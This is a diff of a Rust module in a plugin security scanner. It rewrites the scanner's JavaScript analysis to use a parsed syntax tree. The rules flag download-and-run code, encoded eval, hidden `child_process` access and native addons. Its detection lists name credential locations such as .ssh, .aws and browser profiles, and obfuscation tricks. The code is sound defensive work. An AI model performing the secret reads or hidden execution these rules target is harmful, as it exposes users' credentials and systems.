@@ -1,22 +1,49 @@
-//! Layer 6: static patterns in JavaScript source (design phase 1: lexical, see `lexer.rs`).
+//! Layer 6: patterns in JavaScript source, read from a real syntax tree (oxc), not from text.
 //!
 //! The principle of the design: a pattern that has almost no honest use in a plugin (download then run,
 //! a native addon, `eval` of network or encoded data, a hidden way to reach `child_process`) is `block`. A
 //! pattern with honest uses (spawning `ffmpeg`, naming a host) is not a finding but a recorded capability, and
-//! only a growth of the capabilities calls a human (see `capability.rs`). What cannot be followed (`require(x)`,
-//! `globalThis[x]`) is recorded as `dynamic.*` and is `review`.
+//! only a growth of the capabilities calls a human (see `capability.rs`).
+//!
+//! The rules fail closed. Whatever the scan cannot be sure of is a `review` finding and is never clean: a file
+//! that does not parse, `require(x)` and `import(x)` with a name that is not a constant, `eval` and `Function`
+//! reached any way but a direct call with a literal (`(0, eval)(x)`, `globalThis.eval(x)`, `const e = eval`,
+//! `f.constructor(x)`), `require` used as a value, the global object used as a value, a loader that is not
+//! known. Strings are folded first, so `['child', 'process'].join('_')` is read as `child_process`.
 
 use std::collections::BTreeSet;
 
-use crate::capability::registered_domain;
+use oxc_allocator::Allocator;
+use oxc_ast::ast::{
+    Argument, BinaryOperator, BindingIdentifier, BindingPatternKind, CallExpression, ComputedMemberExpression,
+    ExportAllDeclaration, ExportNamedDeclaration, Expression, ForInStatement, IdentifierReference, ImportDeclaration,
+    ImportExpression, NewExpression, ObjectPropertyKind, SpreadElement, StaticMemberExpression, StringLiteral,
+    TemplateLiteral, UnaryExpression, UnaryOperator, VariableDeclarator,
+};
+use oxc_ast_visit::{Visit, walk};
+use oxc_parser::Parser;
+use oxc_span::SourceType;
+
 use crate::finding::{Class, Finding};
-use crate::lexer::{Tok, Token, lex};
+use crate::fold::{base64_decode, fold, fold_template, percent_decode};
+use crate::host::{Host, classify};
 
 const MAX_PER_CODE_AND_FILE: usize = 5;
+/// The parser recurses on nesting. This much stack per byte of source is more than the deepest construct needs
+/// (measured, debug build, about 2 KiB per level and a level is at least one byte).
+const STACK_PER_BYTE: usize = 4096;
+const MIN_STACK: usize = 64 * 1024 * 1024;
+const MAX_NESTED_DEPTH: u8 = 3;
+
 const NODE_NET_RAW: [&str; 8] = ["net", "tls", "dgram", "dns", "dns/promises", "http2", "ws", "websocket"];
 const NODE_NET_HTTP: [&str; 11] =
     ["http", "https", "undici", "node-fetch", "axios", "got", "superagent", "request", "needle", "ky", "cross-fetch"];
 const SPAWN_MODULES: [&str; 3] = ["child_process", "worker_threads", "cluster"];
+/// Modules that run or load code: a name built from pieces that spells one of these is `block`.
+const HIDDEN_MODULES: [&str; 9] =
+    ["child_process", "vm", "module", "worker_threads", "cluster", "inspector", "repl", "v8", "wasi"];
+/// Modules that reach into the loader or the engine: using them at all is `review`.
+const ENGINE_MODULES: [&str; 6] = ["module", "v8", "inspector", "repl", "wasi", "vm"];
 const SPAWN_CALLS: [&str; 7] = ["exec", "execSync", "execFile", "execFileSync", "spawn", "spawnSync", "fork"];
 const FS_READS: [&str; 7] =
     ["readFile", "readFileSync", "createReadStream", "readdir", "readdirSync", "opendir", "readlink"];
@@ -38,9 +65,11 @@ const FS_WRITES: [&str; 14] = [
 ];
 const FS_CHMOD: [&str; 4] = ["chmod", "chmodSync", "fchmod", "lchmod"];
 const VM_RUN: [&str; 4] = ["runInContext", "runInNewContext", "runInThisContext", "compileFunction"];
-const HIDDEN_EXEC_STRINGS: [&str; 9] =
-    ["eval", "ev", "child_process", "child", "process", "spawn", "exec", "Function", "constructor"];
-const OUTSIDE_ROOTS: [&str; 8] = ["/etc/", "/proc/", "/sys/", "/root/", "/home/", "/Users/", "/var/", "/usr/"];
+const HIDDEN_EXEC_STRINGS: [&str; 10] =
+    ["eval", "ev", "child_process", "child", "process", "spawn", "exec", "Function", "constructor", "require"];
+const GLOBALS: [&str; 2] = ["globalThis", "global"];
+const OUTSIDE_ROOTS: [&str; 6] = ["/etc/", "/proc/", "/sys/", "/root/", "/home/", "/Users/"];
+const SYSTEM_ROOTS: [&str; 7] = ["/usr/", "/var/", "/bin/", "/sbin/", "/opt/", "/Applications/", "/System/"];
 /// Path segments that name credentials or a browser profile wherever they are.
 const SENSITIVE_SEGMENTS: [&str; 8] =
     [".ssh", ".aws", ".gnupg", ".kube", "Keychains", ".mozilla", "google-chrome", "BraveSoftware"];
@@ -74,7 +103,7 @@ const IGNORED_HOSTS: [&str; 10] = [
 pub(crate) struct FileScan {
     /// Capability kinds seen (`net.http`, ...).
     pub observed: BTreeSet<&'static str>,
-    /// Registered domains named by URLs.
+    /// Registered domains (and IP addresses) named by URLs.
     pub domains: BTreeSet<String>,
     /// `process.env.NAME` names read.
     pub env_names: BTreeSet<String>,
@@ -84,26 +113,99 @@ pub(crate) struct FileScan {
     pub uses_files: bool,
     /// The file writes a file at a path outside the plugin's own directories.
     pub writes_outside: bool,
-    /// The lexer could not follow the file to its end.
+    /// The file could not be read to its end.
     pub incomplete: bool,
-    /// Relative module specifiers (`./x.mjs`, `../lib/y`) the file imports.
-    pub imports: Vec<String>,
-    /// The file loads a module by a name that is not a literal, so it may load any file.
-    pub dynamic_import: bool,
     /// Findings, located in the file.
     pub findings: Vec<Finding>,
+    /// Short string constants of the file: how other files and archive entries are named.
+    pub mentions: BTreeSet<String>,
+    /// The file loads a module by a name that is not a constant.
+    pub dynamic_import: bool,
 }
 
-struct Ctx<'a> {
-    path: &'a str,
-    tokens: Vec<Token>,
-    out: FileScan,
-    counts: Vec<(&'static str, usize)>,
-    modules: BTreeSet<String>,
-    sensitive_line: Option<u32>,
-    outside_line: Option<u32>,
-    hex_idents: usize,
-    flags: Flags,
+/// Scans one JavaScript file. `path` is the path inside the plugin directory.
+pub(crate) fn scan_file(path: &str, data: &[u8], max_bytes: u64) -> FileScan {
+    if data.len() as u64 > max_bytes {
+        return failed(
+            path,
+            "code.too_large",
+            format!("is {} bytes, more than the {max_bytes} the code rules read, so it was not analysed", data.len()),
+        );
+    }
+    let text = String::from_utf8_lossy(data);
+    let stack = MIN_STACK.max(data.len().saturating_mul(STACK_PER_BYTE));
+    let outcome = std::thread::scope(|scope| {
+        std::thread::Builder::new()
+            .stack_size(stack)
+            .spawn_scoped(scope, || analyse(path, &text, 0, SourceKind::of(path)))
+            .map(std::thread::ScopedJoinHandle::join)
+    });
+    match outcome {
+        Ok(Ok(scan)) => scan,
+        Ok(Err(_)) => failed(path, "code.unparsed", "made the parser fail, so what it does is not known".to_owned()),
+        Err(_) => failed(path, "code.too_large", "could not be read: no thread for the parser".to_owned()),
+    }
+}
+
+fn failed(path: &str, code: &'static str, what: String) -> FileScan {
+    let mut scan = FileScan { incomplete: true, ..FileScan::default() };
+    scan.findings.push(Finding::new(code, Class::Review, format!("`{path}` {what}")).at(path, None));
+    scan
+}
+
+#[derive(Clone, Copy)]
+enum SourceKind {
+    Module,
+    Script,
+    Other(SourceTypeChoice),
+}
+
+#[derive(Clone, Copy)]
+enum SourceTypeChoice {
+    Unambiguous,
+    FromPath,
+}
+
+impl SourceKind {
+    fn of(path: &str) -> Self {
+        match crate::files::extension(path).as_str() {
+            "mjs" => Self::Module,
+            "cjs" => Self::Script,
+            "ts" | "mts" | "cts" | "tsx" | "jsx" => Self::Other(SourceTypeChoice::FromPath),
+            _ => Self::Other(SourceTypeChoice::Unambiguous),
+        }
+    }
+
+    fn source_type(self, path: &str) -> SourceType {
+        match self {
+            Self::Module => SourceType::mjs(),
+            Self::Script => SourceType::cjs(),
+            Self::Other(SourceTypeChoice::FromPath) => {
+                SourceType::from_path(path).unwrap_or_else(|_| SourceType::unambiguous())
+            }
+            Self::Other(SourceTypeChoice::Unambiguous) => SourceType::unambiguous(),
+        }
+    }
+}
+
+/// Parses and analyses `source`. `nested` counts the `data:` modules that led here.
+fn analyse(path: &str, source: &str, nested: u8, kind: SourceKind) -> FileScan {
+    let allocator = Allocator::default();
+    let parsed = Parser::new(&allocator, source, kind.source_type(path)).parse();
+    let mut rules = Rules::new(path, source, nested);
+    if parsed.panicked || !parsed.errors.is_empty() {
+        let why = parsed.errors.first().map_or_else(String::new, |error| format!(": {}", error.message));
+        rules.out.incomplete = true;
+        rules.push(
+            "code.unparsed",
+            Class::Review,
+            None,
+            format!("does not parse as JavaScript{why}, so what it does is not fully known"),
+        );
+    }
+    rules.visit_program(&parsed.program);
+    rules.finish();
+    rules.out
 }
 
 #[derive(Default)]
@@ -115,490 +217,404 @@ struct Flags {
     chmod: bool,
     spawn: bool,
     decoder: bool,
+    char_codes: bool,
     console: bool,
-    shift_rotator: bool,
 }
 
-/// Scans one JavaScript file. `path` is the path inside the plugin directory.
-pub(crate) fn scan_file(path: &str, data: &[u8]) -> FileScan {
-    let lexed = lex(data);
-    let mut ctx = Ctx {
-        path,
-        tokens: lexed.tokens,
-        out: FileScan { incomplete: lexed.incomplete, ..FileScan::default() },
-        counts: Vec::new(),
-        modules: BTreeSet::new(),
-        sensitive_line: None,
-        outside_line: None,
-        hex_idents: 0,
-        flags: Flags::default(),
-    };
-    if lexed.incomplete {
-        ctx.push("code.unparsed", Class::Review, None, "the file could not be read to its end (an unterminated string, comment or template), so what it does is not fully known".to_owned());
+struct SpawnCall {
+    name: String,
+    line: u32,
+    shell_from_input: bool,
+    /// The literal command downloads something and runs it (`curl ... | sh`).
+    download_and_run: bool,
+}
+
+struct FsCall {
+    name: String,
+    line: u32,
+    first_literal: Option<String>,
+}
+
+struct Rules {
+    path: String,
+    line_starts: Vec<usize>,
+    out: FileScan,
+    counts: Vec<(&'static str, usize)>,
+    modules: BTreeSet<String>,
+    spawn_calls: Vec<SpawnCall>,
+    fs_calls: Vec<FsCall>,
+    sensitive_line: Option<u32>,
+    hex_idents: usize,
+    env_enumerating: u32,
+    flags: Flags,
+    nested: u8,
+}
+
+impl Rules {
+    fn new(path: &str, source: &str, nested: u8) -> Self {
+        let mut line_starts = vec![0];
+        line_starts.extend(source.bytes().enumerate().filter(|(_, byte)| *byte == b'\n').map(|(at, _)| at + 1));
+        Self {
+            path: path.to_owned(),
+            line_starts,
+            out: FileScan::default(),
+            counts: Vec::new(),
+            modules: BTreeSet::new(),
+            spawn_calls: Vec::new(),
+            fs_calls: Vec::new(),
+            sensitive_line: None,
+            hex_idents: 0,
+            env_enumerating: 0,
+            flags: Flags::default(),
+            nested,
+        }
     }
-    ctx.collect_modules();
-    ctx.walk();
-    ctx.finish();
-    ctx.out
-}
 
-impl Ctx<'_> {
+    fn line(&self, offset: u32) -> u32 {
+        let at = self.line_starts.partition_point(|start| *start <= offset as usize);
+        u32::try_from(at).unwrap_or(u32::MAX)
+    }
+
     fn push(&mut self, code: &'static str, class: Class, line: Option<u32>, message: String) {
         match self.counts.iter_mut().find(|entry| entry.0 == code) {
             Some(entry) if entry.1 >= MAX_PER_CODE_AND_FILE => return,
             Some(entry) => entry.1 += 1,
             None => self.counts.push((code, 1)),
         }
-        self.out.findings.push(Finding::new(code, class, message).at(self.path, line));
+        self.out.findings.push(Finding::new(code, class, message).at(&self.path, line));
     }
 
-    fn tok(&self, index: usize) -> Option<&Tok> {
-        self.tokens.get(index).map(|token| &token.tok)
-    }
-
-    fn line(&self, index: usize) -> Option<u32> {
-        self.tokens.get(index).map(|token| token.line)
-    }
-
-    fn ident(&self, index: usize) -> Option<&str> {
-        match self.tok(index) {
-            Some(Tok::Ident(word)) => Some(word.as_str()),
-            _ => None,
+    /// `eval` and `Function` in any way that is not a direct call with a literal.
+    fn eval_like(&mut self, what: &str, line: u32, encoded: bool) {
+        self.out.observed.insert("dynamic.eval");
+        self.flags.eval_nonliteral = true;
+        self.flags.eval_line = line;
+        if encoded {
+            self.push(
+                "code.eval",
+                Class::Block,
+                Some(line),
+                format!("{what} runs code taken from the network or decoded from base64 or hex"),
+            );
+        } else {
+            self.push("code.eval", Class::Review, Some(line), format!("{what} runs code that is not a literal"));
         }
     }
 
-    fn is_ident(&self, index: usize, word: &str) -> bool {
-        self.ident(index) == Some(word)
-    }
-
-    fn is_punct(&self, index: usize, ch: char) -> bool {
-        self.tok(index) == Some(&Tok::Punct(ch))
-    }
-
-    fn string(&self, index: usize) -> Option<&str> {
-        match self.tok(index) {
-            Some(Tok::Str(text)) => Some(text.as_str()),
-            _ => None,
-        }
-    }
-
-    fn prev_is_dot(&self, index: usize) -> bool {
-        index > 0 && self.is_punct(index - 1, '.')
-    }
-
-    /// The index after the `)` that closes the `(` at `open`, looking at most `max` tokens ahead.
-    fn close_paren(&self, open: usize, max: usize) -> usize {
-        let mut depth = 0_usize;
-        for offset in 0..max {
-            let index = open + offset;
-            match self.tok(index) {
-                Some(Tok::Punct('(')) => depth += 1,
-                Some(Tok::Punct(')')) => {
-                    depth = depth.saturating_sub(1);
-                    if depth == 0 {
-                        return index + 1;
-                    }
-                }
-                None => return index,
-                _ => {}
-            }
-        }
-        open + max
-    }
-
-    /// Whether the call whose `(` is at `open` has one string literal as its only argument.
-    fn literal_only_arg(&self, open: usize) -> bool {
-        self.string(open + 1).is_some() && (self.is_punct(open + 2, ')') || self.is_punct(open + 2, ','))
-    }
-
-    fn window_has(&self, from: usize, to: usize, pred: impl Fn(&Tok) -> bool) -> bool {
-        (from..to).any(|index| self.tok(index).is_some_and(&pred))
-    }
-
-    /// Pass 1: the modules the file loads, so pass 2 knows whether `exec` is `child_process`'s.
-    fn collect_modules(&mut self) {
-        for index in 0..self.tokens.len() {
-            if self.is_ident(index, "export") {
-                for ahead in 1..40 {
-                    if self.is_ident(index + ahead, "from") {
-                        if let Some(module) = self.string(index + ahead + 1) {
-                            self.modules.insert(strip_node(module));
-                        }
-                        break;
-                    }
-                    if self.is_punct(index + ahead, ';') {
-                        break;
-                    }
-                }
-            }
-            if self.is_ident(index, "require") && self.is_punct(index + 1, '(') {
-                if let Some(module) = self.string(index + 2).filter(|_| self.is_punct(index + 3, ')')) {
-                    self.modules.insert(strip_node(module));
-                }
-            } else if self.is_ident(index, "import") {
-                if let Some(module) = self.string(index + 1) {
-                    self.modules.insert(strip_node(module));
-                } else if self.is_punct(index + 1, '(') {
-                    if let Some(module) = self.string(index + 2).filter(|_| self.is_punct(index + 3, ')')) {
-                        self.modules.insert(strip_node(module));
-                    }
-                } else {
-                    for ahead in 1..40 {
-                        if self.is_ident(index + ahead, "from") {
-                            if let Some(module) = self.string(index + ahead + 1) {
-                                self.modules.insert(strip_node(module));
-                            }
-                            break;
-                        }
-                        if self.is_punct(index + ahead, ';') {
-                            break;
-                        }
-                    }
-                }
-            }
-        }
-        let modules: Vec<String> = self.modules.iter().cloned().collect();
-        self.out.imports =
-            modules.iter().filter(|module| module.starts_with("./") || module.starts_with("../")).cloned().collect();
-        for module in modules {
-            self.module_capability(&module, None);
-        }
-    }
-
-    fn module_capability(&mut self, module: &str, line: Option<u32>) {
-        if SPAWN_MODULES.contains(&module) {
-            self.out.observed.insert("proc.spawn");
-        }
-        if NODE_NET_RAW.contains(&module) {
-            self.out.observed.insert("net.raw");
-            self.flags.net = true;
-        }
-        if NODE_NET_HTTP.contains(&module) {
-            self.out.observed.insert("net.http");
-            self.flags.net = true;
-        }
-        if module.ends_with(".node") || module == "bindings" || module == "node-gyp-build" {
-            self.out.observed.insert("native");
-            if module.ends_with(".node") {
-                self.push("code.native", Class::Block, line, format!("`{module}` loads a native addon"));
-            }
-        }
-    }
-
-    fn walk(&mut self) {
-        for index in 0..self.tokens.len() {
-            let line = self.line(index);
-            match self.tok(index).cloned() {
-                Some(Tok::Ident(word)) => self.on_ident(index, &word, line),
-                Some(Tok::Str(text)) => self.on_string(index, &text, line),
-                _ => {}
-            }
-        }
-    }
-
-    fn on_ident(&mut self, index: usize, word: &str, line: Option<u32>) {
-        let call = self.is_punct(index + 1, '(');
-        let after_dot = self.prev_is_dot(index);
-        if word.starts_with("_0x") && word.len() >= 6 && word.bytes().skip(3).all(|byte| byte.is_ascii_hexdigit()) {
-            self.hex_idents += 1;
-        }
-        match word {
-            "require" if call => self.on_require(index, line),
-            "import" if call => {
-                if !(self.literal_only_arg(index + 1)) {
-                    self.dynamic_load(index, "import(...)", line);
-                }
-            }
-            "fetch" if call && !after_dot => {
-                self.out.observed.insert("net.http");
-                self.flags.net = true;
-            }
-            "XMLHttpRequest" => {
-                self.out.observed.insert("net.http");
-                self.flags.net = true;
-            }
-            "WebSocket" | "EventSource" => {
-                self.out.observed.insert("net.raw");
-                self.flags.net = true;
-            }
-            "eval" if call && !after_dot => self.on_eval(index, "eval", line),
-            "Function" if call => self.on_eval(index, "Function", line),
-            _ if call && VM_RUN.contains(&word) => self.on_eval(index, "vm", line),
-            "Script" if call && index >= 2 && self.is_ident(index - 2, "vm") => self.on_eval(index, "vm.Script", line),
-            "homedir" if call => {
-                self.out.observed.insert("fs.outside");
-                self.outside_line.get_or_insert(line.unwrap_or(0));
-                self.push(
-                    "code.fs_outside",
-                    Class::Review,
-                    line,
-                    "reads the home directory of the user (`os.homedir()`)".to_owned(),
-                );
-            }
-            "process" if self.is_punct(index + 1, '.') => self.on_process(index, line),
-            "globalThis" | "global" | "window" if self.is_punct(index + 1, '[') => self.on_global_index(index, line),
-            "constructor"
-                if after_dot
-                    && index >= 2
-                    && (self.is_ident(index - 2, "constructor") || self.is_ident(index - 2, "prototype")) =>
-            {
-                self.out.observed.insert("dynamic.eval");
-                self.push(
-                    "code.dynamic_require",
-                    Class::Block,
-                    line,
-                    "reaches `Function` through `constructor.constructor`".to_owned(),
-                );
-            }
-            "atob" => self.flags.decoder = true,
-            "fromCharCode" | "charCodeAt" => self.flags.decoder = self.flags.decoder || self.flags.shift_rotator,
-            "shift" | "push" if after_dot => self.flags.shift_rotator = true,
-            "secrets" => self.out.uses_secrets = true,
-            "fileOut" => self.out.uses_files = true,
-            "console"
-                if self.is_punct(index + 1, '.')
-                    && (self.is_ident(index + 2, "log") || self.is_ident(index + 2, "info")) =>
-            {
-                self.flags.console = true;
-            }
-            _ if call && SPAWN_CALLS.contains(&word) && self.modules_has_spawn() => self.on_spawn(index, word, line),
-            _ if call && after_dot && FS_CHMOD.contains(&word) => self.flags.chmod = true,
-            _ if call && FS_READS.contains(&word) && self.modules_has_fs() => {
-                self.out.observed.insert("fs.read");
-            }
-            _ if call && FS_WRITES.contains(&word) && self.modules_has_fs() => self.on_fs_write(index, line),
-            _ => {}
-        }
-    }
-
-    fn modules_has_spawn(&self) -> bool {
-        SPAWN_MODULES.iter().any(|module| self.modules.contains(*module))
-    }
-
-    fn modules_has_fs(&self) -> bool {
-        self.modules.contains("fs") || self.modules.contains("fs/promises") || self.modules.contains("fs-extra")
-    }
-
-    fn on_require(&mut self, index: usize, line: Option<u32>) {
-        if self.prev_is_dot(index) {
+    fn eval_call(&mut self, what: &str, arguments: &[Argument<'_>], line: u32) {
+        let plain_literal = |argument: &Argument<'_>| {
+            matches!(argument.as_expression().map(Expression::get_inner_expression), Some(Expression::StringLiteral(_)))
+                || matches!(argument.as_expression().map(Expression::get_inner_expression), Some(Expression::TemplateLiteral(template)) if template.expressions.is_empty())
+        };
+        if !arguments.is_empty() && arguments.iter().all(plain_literal) {
             return;
         }
-        let open = index + 1;
-        if !self.literal_only_arg(open) {
-            self.dynamic_load(index, "require(...)", line);
-            return;
+        let mut probe = Probe::default();
+        for argument in arguments {
+            probe.visit_argument(argument);
         }
-        if let Some(module) = self.string(open + 1).map(strip_node) {
-            self.module_capability(&module, line);
-        }
+        self.eval_like(what, line, probe.encoded);
     }
 
-    /// `require(x)` or `import(x)` with an argument that is not a string literal.
-    fn dynamic_load(&mut self, index: usize, what: &str, line: Option<u32>) {
-        let open = index + 1;
-        let end = self.close_paren(open, 40);
-        let hidden = self.window_has(
-            open,
-            end,
-            |tok| matches!(tok, Tok::Str(text) if HIDDEN_EXEC_STRINGS.contains(&text.as_str())),
-        );
+    fn dynamic_load(&mut self, what: &str, line: u32, hidden: bool) {
+        self.out.dynamic_import = true;
         self.out.observed.insert("dynamic.require");
         if hidden {
             self.push(
                 "code.dynamic_require",
                 Class::Block,
-                line,
-                format!("`{what}` builds the name of `child_process` or `eval` from pieces"),
+                Some(line),
+                format!("{what} builds the name of `child_process` or `eval` from pieces"),
             );
         } else {
             self.push(
                 "code.dynamic_require",
                 Class::Review,
-                line,
-                format!("`{what}` loads a module whose name is not a literal, so what it loads cannot be known"),
+                Some(line),
+                format!("{what} loads a module whose name is not a constant, so what it loads cannot be known"),
             );
         }
     }
 
-    fn on_global_index(&mut self, index: usize, line: Option<u32>) {
-        let open = index + 1;
-        let mut end = open + 1;
-        while end < open + 20 && !self.is_punct(end, ']') && self.tok(end).is_some() {
-            end += 1;
-        }
-        let hidden = self.window_has(
-            open,
-            end,
-            |tok| matches!(tok, Tok::Str(text) if HIDDEN_EXEC_STRINGS.contains(&text.as_str())),
-        );
+    fn indirect(&mut self, what: &str, line: u32) {
         self.out.observed.insert("dynamic.require");
-        let class = if hidden { Class::Block } else { Class::Review };
+        self.out.dynamic_import = true;
         self.push(
             "code.dynamic_require",
-            class,
-            line,
-            "reaches a global by a computed name, a way to hide `eval` or `require`".to_owned(),
+            Class::Review,
+            Some(line),
+            format!("{what}, a way to reach `require` or `eval` that cannot be followed"),
         );
     }
 
-    fn on_eval(&mut self, index: usize, what: &str, line: Option<u32>) {
-        let open = index + 1;
-        if self.literal_only_arg(open) {
-            return;
+    /// A reference to a name by itself (not as the object of a member access and not as a direct call).
+    fn ident_value(&mut self, name: &str, line: u32) {
+        if name.starts_with("_0x") && name.len() >= 6 && name.bytes().skip(3).all(|byte| byte.is_ascii_hexdigit()) {
+            self.hex_idents += 1;
         }
-        let end = self.close_paren(open, 400);
-        let encoded = self.window_has(open, end, |tok| match tok {
-            Tok::Ident(word) => matches!(word.as_str(), "atob" | "fetch" | "http" | "https" | "response" | "res"),
-            Tok::Str(text) => matches!(text.as_str(), "base64" | "hex"),
-            _ => false,
-        });
-        self.out.observed.insert("dynamic.eval");
-        self.flags.eval_nonliteral = true;
-        self.flags.eval_line = line.unwrap_or(0);
-        if encoded {
-            self.push(
-                "code.eval",
-                Class::Block,
-                line,
-                format!("`{what}` runs code taken from the network or decoded from base64 or hex"),
-            );
-        } else {
-            self.push("code.eval", Class::Review, line, format!("`{what}` runs code that is not a literal"));
-        }
-    }
-
-    fn on_spawn(&mut self, index: usize, word: &str, line: Option<u32>) {
-        self.out.observed.insert("proc.spawn");
-        self.flags.spawn = true;
-        let open = index + 1;
-        let shell = matches!(word, "exec" | "execSync");
-        let end = self.close_paren(open, 200);
-        let shell_option = (open..end)
-            .any(|at| self.is_ident(at, "shell") && self.is_punct(at + 1, ':') && self.is_ident(at + 2, "true"));
-        if (shell && !self.literal_only_arg(open)) || shell_option {
-            self.push(
-                "code.exec",
-                Class::Review,
-                line,
-                format!("`{word}` runs a shell command that is built from input"),
-            );
-        }
-    }
-
-    fn on_fs_write(&mut self, index: usize, line: Option<u32>) {
-        self.out.observed.insert("fs.write");
-        self.flags.write = true;
-        let open = index + 1;
-        if let Some(target) = self.string(open + 1).map(str::to_owned)
-            && (target.starts_with('/') || target.starts_with("~/") || target.starts_with(".."))
-            && !target.starts_with("/tmp/")
-        {
-            self.out.writes_outside = true;
-            self.out.observed.insert("fs.outside");
-            self.push(
-                "perm.write_outside",
-                Class::Review,
-                line,
-                format!("writes `{target}`, outside the plugin's output and temporary directories"),
-            );
-        }
-    }
-
-    fn on_process(&mut self, index: usize, line: Option<u32>) {
-        let member = self.ident(index + 2).map(str::to_owned);
-        match member.as_deref() {
-            Some("dlopen") => {
-                self.out.observed.insert("native");
-                self.push("code.native", Class::Block, line, "`process.dlopen` loads a native addon".to_owned());
+        match name {
+            "eval" | "Function" => {
+                self.eval_like(&format!("`{name}` used without a direct call (an indirect eval)"), line, false);
             }
-            Some("binding") => {
-                self.out.observed.insert("native");
+            "require" => self.indirect("`require` used as a value", line),
+            "globalThis" | "global" => self.indirect(&format!("`{name}` used as a value"), line),
+            "process" => self.indirect("`process` used as a value", line),
+            "fetch" | "XMLHttpRequest" => self.net("net.http"),
+            "WebSocket" | "EventSource" => self.net("net.raw"),
+            "Worker" | "SharedWorker" => {
+                self.out.observed.insert("proc.spawn");
+            }
+            "WebAssembly" => {
+                self.out.observed.insert("dynamic.eval");
                 self.push(
-                    "code.exec",
+                    "code.eval",
                     Class::Review,
-                    line,
-                    "`process.binding` reaches the internals of Node".to_owned(),
+                    Some(line),
+                    "`WebAssembly` runs compiled code the scan cannot read".to_owned(),
                 );
             }
-            Some("env") => self.on_env(index, line),
+            "atob" => self.flags.decoder = true,
+            "fromCharCode" | "parseInt" => self.flags.char_codes = true,
+            "secrets" => self.out.uses_secrets = true,
+            "fileOut" => self.out.uses_files = true,
             _ => {}
         }
     }
 
-    /// `process.env.NAME`, `process.env["NAME"]` read one variable; anything else enumerates them.
-    fn on_env(&mut self, index: usize, line: Option<u32>) {
-        let after = index + 3;
-        if self.is_punct(after, '.')
-            && let Some(name) = self.ident(after + 1).map(str::to_owned)
-        {
-            self.out.observed.insert("env.read");
-            self.out.env_names.insert(name);
-            return;
+    fn net(&mut self, kind: &'static str) {
+        self.out.observed.insert(kind);
+        self.flags.net = true;
+    }
+
+    /// `object.property`, where `property` is a name that is dangerous on any object.
+    fn property(&mut self, property: &str, line: u32) {
+        match property {
+            "eval" | "Function" => {
+                self.eval_like(&format!("`.{property}` used without a direct call (an indirect eval)"), line, false);
+            }
+            "require" | "mainModule" | "_load" | "createRequire" | "_resolveFilename" => {
+                self.indirect(&format!("`.{property}` loads modules"), line);
+            }
+            "binding" | "_linkedBinding" => {
+                self.out.observed.insert("native");
+                self.push(
+                    "code.exec",
+                    Class::Review,
+                    Some(line),
+                    format!("`.{property}` reaches the internals of Node"),
+                );
+            }
+            "dlopen" => {
+                self.out.observed.insert("native");
+                self.push("code.native", Class::Block, Some(line), "`.dlopen` loads a native addon".to_owned());
+            }
+            "secrets" => self.out.uses_secrets = true,
+            "fromCharCode" | "charCodeAt" => self.flags.char_codes = true,
+            _ => {}
         }
-        if self.is_punct(after, '[') {
-            if let Some(name) = self.string(after + 1).map(str::to_owned) {
+    }
+
+    /// `process.env.NAME` (`Some`), or `process.env` alone (`None`).
+    fn env(&mut self, name: Option<&str>, line: u32) {
+        match name {
+            Some(name) => {
                 self.out.observed.insert("env.read");
-                self.out.env_names.insert(name);
-                return;
+                self.out.env_names.insert(name.to_owned());
             }
-        } else if self.destructured_names(index, line) {
+            None => {
+                self.out.observed.insert("env.enum");
+                let (class, what) = if self.env_enumerating > 0 {
+                    (Class::Review, "lists all environment variables (`process.env` copied or iterated)")
+                } else {
+                    (Class::Info, "passes all of `process.env` on as a value")
+                };
+                self.push("code.env_enum", class, Some(line), what.to_owned());
+            }
+        }
+    }
+
+    fn module_spec(&mut self, spec: &str, line: u32, folded: bool) {
+        self.out.mentions.insert(spec.chars().take(300).collect());
+        let module = spec.strip_prefix("node:").unwrap_or(spec);
+        if folded && HIDDEN_MODULES.contains(&module) {
+            self.dynamic_load("a module name", line, true);
+        }
+        if spec.starts_with("data:") {
+            self.data_url(spec, line);
             return;
         }
-        self.out.observed.insert("env.enum");
-        self.push(
-            "code.env_enum",
-            Class::Review,
-            line,
-            "reads all environment variables (`process.env` as a whole)".to_owned(),
-        );
-    }
-
-    /// `const { A, B } = process.env` reads the named variables only.
-    fn destructured_names(&mut self, index: usize, _line: Option<u32>) -> bool {
-        if index < 3 || !self.is_punct(index - 1, '=') || !self.is_punct(index - 2, '}') {
-            return false;
+        if spec.starts_with("http:") || spec.starts_with("https:") {
+            self.net("net.http");
+            self.flags.eval_nonliteral = true;
+            self.flags.eval_line = line;
+            self.push(
+                "code.download_exec",
+                Class::Block,
+                Some(line),
+                format!("imports a module from the network (`{}`)", shorten(spec)),
+            );
+            return;
         }
-        let mut names = Vec::new();
-        let mut at = index - 3;
-        loop {
-            match self.tok(at) {
-                Some(Tok::Punct('{')) => break,
-                Some(Tok::Ident(word)) => names.push(word.clone()),
-                Some(Tok::Punct(',' | ':' | '=')) | Some(Tok::Str(_)) | Some(Tok::Num) => {}
-                _ => return false,
+        if module.ends_with(".node") {
+            self.out.observed.insert("native");
+            self.push("code.native", Class::Block, Some(line), format!("`{}` loads a native addon", shorten(module)));
+            return;
+        }
+        if module.starts_with("./")
+            || module.starts_with("../")
+            || module.starts_with("file:")
+            || module.starts_with('/')
+        {
+            if module.starts_with('/') {
+                self.out.observed.insert("fs.outside");
+                self.push(
+                    "code.fs_outside",
+                    Class::Review,
+                    Some(line),
+                    format!("loads `{}` from outside the plugin", shorten(module)),
+                );
             }
-            if at == 0 || names.len() > 64 {
-                return false;
-            }
-            at -= 1;
+            return;
         }
-        self.out.observed.insert("env.read");
-        // `{ A: renamed }` also lists `renamed`: over counting names only widens what a reader sees.
-        self.out.env_names.extend(names);
-        true
-    }
-
-    fn on_string(&mut self, index: usize, text: &str, line: Option<u32>) {
-        self.hosts(text, line);
-        if text.starts_with("$file") || text == "$file_out" {
-            self.out.uses_files = true;
+        self.modules.insert(module.to_owned());
+        if SPAWN_MODULES.contains(&module) {
+            self.out.observed.insert("proc.spawn");
         }
-        if text == "constructor" && index >= 1 && self.is_punct(index - 1, '[') {
-            self.out.observed.insert("dynamic.eval");
+        if NODE_NET_RAW.contains(&module) {
+            self.net("net.raw");
+        }
+        if NODE_NET_HTTP.contains(&module) {
+            self.net("net.http");
+        }
+        if module == "process" {
+            self.out.observed.insert("env.enum");
+        }
+        if ENGINE_MODULES.contains(&module) && module != "vm" {
+            self.out.observed.insert("dynamic.require");
             self.push(
                 "code.dynamic_require",
                 Class::Review,
-                line,
-                "reaches `constructor` by a computed name".to_owned(),
+                Some(line),
+                format!("loads `{module}`, which reaches into the module loader or the engine"),
             );
         }
